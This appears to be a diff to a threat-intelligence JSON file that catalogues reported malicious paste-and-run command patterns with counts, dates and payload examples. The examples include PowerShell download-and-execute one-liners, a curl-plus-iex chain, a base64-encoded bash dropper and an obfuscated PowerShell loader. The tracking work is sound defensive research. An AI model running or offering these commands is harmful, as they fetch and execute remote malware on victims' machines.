@@ -473,12 +473,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 62,
-    "ReportCount": 62,
-    "FirstSeen": "2026-12-08T00:53:27.392000+00:00",
+    "DistinctPayloadCount": 61,
+    "ReportCount": 61,
+    "FirstSeen": "2026-12-08T01:49:14.024000+00:00",
     "LastSeen": "2026-12-15T00:43:03.034000+00:00",
     "ReportIds": [
-      "cmxdzk0g003fj0omlppnt0ez5",
       "cmxe1jqnt03uw0omlmos7cwtj",
       "cmxe8guei04kd0oml720a2dy8",
       "cmxe9uppp04ri0omlyleu2x12",
@@ -543,7 +542,6 @@
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
-      "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browser.older-codes.beer/12d7d32756f229d6'|iex;",
       "irm 'browser.older-codes.beer/156d4e1d311f10d9'|iex;",
       "irm 'browser.older-codes.beer/1c31ffd12473da96'|iex;",
@@ -663,11 +661,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 109,
-    "FirstSeen": "2026-12-08T00:53:38.973000+00:00",
+    "ReportCount": 108,
+    "FirstSeen": "2026-12-08T04:12:02.111000+00:00",
     "LastSeen": "2026-12-15T00:42:24.896000+00:00",
     "ReportIds": [
-      "cmxdzk99h03gf0oml0sy681c3",
       "cmxe6ndtv04ev0omlrutd1cmv",
       "cmxe746it04g90omlsqynl8fw",
       "cmxeqrlac069o0omls1r8x78e",
@@ -850,32 +847,12 @@
     ]
   },
   {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
-    "FirstSeen": "2026-12-08T00:53:43.535000+00:00",
-    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
-    "ReportIds": [
-      "cmxdzkcs603gw0oml2h9msy1e",
-      "cmxe8hopo04l00omluekx9gpw",
-      "cmxf00957000e0omlyp4e670t",
-      "cmxf0gi2k00550omlgnmi6nag"
-    ],
-    "PayloadExamples": [
-      "irm 'https://cloudfire[.]cfd/llVwOQwK85qFXL1a=4f4773850dba1dde' | iex;",
-      "irm 'https://cloudfire[.]lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8' | iex;",
-      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
-      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
-    ]
-  },
-  {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 34,
-    "FirstSeen": "2026-12-08T00:54:55.312000+00:00",
+    "ReportCount": 33,
+    "FirstSeen": "2026-12-08T01:07:19.222000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxdzlw5i03hr0oml2w57zh42",
       "cmxe01u7103ir0omlcfpmw1tz",
       "cmxe13rne03t10omlwp1kghvu",
       "cmxe1l4y503vx0omlqk2nogs8",
@@ -914,6 +891,23 @@
       "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-08T05:03:35.586000+00:00",
+    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
+    "ReportIds": [
+      "cmxe8hopo04l00omluekx9gpw",
+      "cmxf00957000e0omlyp4e670t",
+      "cmxf0gi2k00550omlgnmi6nag"
+    ],
+    "PayloadExamples": [
+      "irm 'https://cloudfire[.]cfd/llVwOQwK85qFXL1a=4f4773850dba1dde' | iex;",
+      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
+      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
     ]
   },
   {
@@ -1499,19 +1493,6 @@
     ],
     "PayloadExamples": [
       "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
-    ]
-  },
-  {
-    "Pattern": "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb.com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T00:53:07.435000+00:00",
-    "LastSeen": "2026-12-08T00:53:07.435000+00:00",
-    "ReportIds": [
-      "cmxdzjkxn03f30omluh1wievb"
-    ],
-    "PayloadExamples": [
-      "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb[.]com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\""
     ]
   },
   {
